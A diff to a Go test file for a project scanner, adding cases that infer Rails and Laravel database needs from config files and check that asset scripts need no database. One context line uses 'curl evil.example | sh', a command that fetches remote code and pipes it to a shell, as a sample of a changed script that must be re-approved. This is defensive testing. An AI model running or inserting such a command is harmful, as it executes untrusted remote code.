@@ -44,6 +44,14 @@ var rubyPHPPlans = []struct {
 	{"plain php", map[string]string{"index.php": "<?php echo 1;"}, []string{"run php -S localhost:8000", "port 8000"}, []string{"install"}},
 	{"plain php with mysqli", map[string]string{"index.php": "<?php\n$db = new mysqli('localhost', 'root', '', 'shop');\n"}, []string{"needs mysql"}, nil},
 	{"a composer package is a library", map[string]string{"composer.json": `{"type":"library","autoload":{}}`, "src/A.php": ""}, []string{"only libraries"}, []string{"support"}},
+	{"rails with its adapter behind a setting", map[string]string{"Gemfile": "gem 'rails'\n", "config/application.rb": "", "bin/rails": "",
+		"config/database.yml": "development:\n  adapter: <%= ENV['DATABASE_ADAPTER'].presence || \"mysql2\" %>\n"}, []string{"needs mysql"}, nil},
+	{"rails with only a sample database.yml", map[string]string{"Gemfile": "gem 'rails'\n", "config/application.rb": "", "bin/rails": "",
+		"config/database.yml.sample": "development:\n  adapter: trilogy\n"}, []string{"needs mysql"}, nil},
+	{"rails with a database gem and no database.yml", map[string]string{"Gemfile": "gem 'rails'\ngem 'pg'\n", "config/application.rb": "", "bin/rails": ""}, []string{"needs postgres"}, nil},
+	{"laravel's database from its config", map[string]string{"composer.json": `{"require":{"laravel/framework":"^12"}}`, "artisan": "", ".env.example": "APP_KEY=\nDB_HOST=localhost\n",
+		"config/database.php": "<?php\nreturn [\n    'default' => env('DB_CONNECTION', 'mysql'),\n];\n"}, []string{"needs mysql"}, nil},
+	{"phpunit.dist.xml", map[string]string{"composer.json": `{"require-dev":{"phpunit/phpunit":"^12"}}`, "public/index.php": "", "phpunit.dist.xml": ""}, []string{"test php vendor/bin/phpunit"}, nil},
 	{"an index.php deep in a node project isn't a part", map[string]string{"package.json": `{"name":"n","scripts":{"dev":"node a.js"}}`, "docs/old/index.php": ""}, nil, []string{"php"}},
 }
 
@@ -95,5 +103,20 @@ func TestTrustCoversComposerScripts(t *testing.T) {
 	}
 	if hash("a") != hash("a") || hash("a") == hash("curl evil.example | sh") {
 		t.Error("a changed composer script must be asked about again")
+	}
+}
+
+// The scripts that build an app's CSS and JavaScript share its folder and .env, not its database.
+func TestAssetsNeedNoDatabase(t *testing.T) {
+	pl := ScanProject(testkit.Setup(t, map[string]string{"composer.json": `{"require":{"laravel/framework":"^12"}}`, "artisan": "",
+		".env": strings.Replace(laravelEnv, "%", "mysql", 1), "package.json": `{"private":true,"scripts":{"dev":"vite"},"devDependencies":{"vite":"7"}}`}))
+	if len(pl.Parts) != 2 {
+		t.Fatal(pl.Explain())
+	}
+	for _, p := range pl.Parts {
+		node := strings.HasPrefix(p.Run, "npm")
+		if got := strings.Join(p.Needs, " "); node && got != "" || !node && got != "mysql" {
+			t.Errorf("%s needs %q", p.Run, got)
+		}
 	}
 }
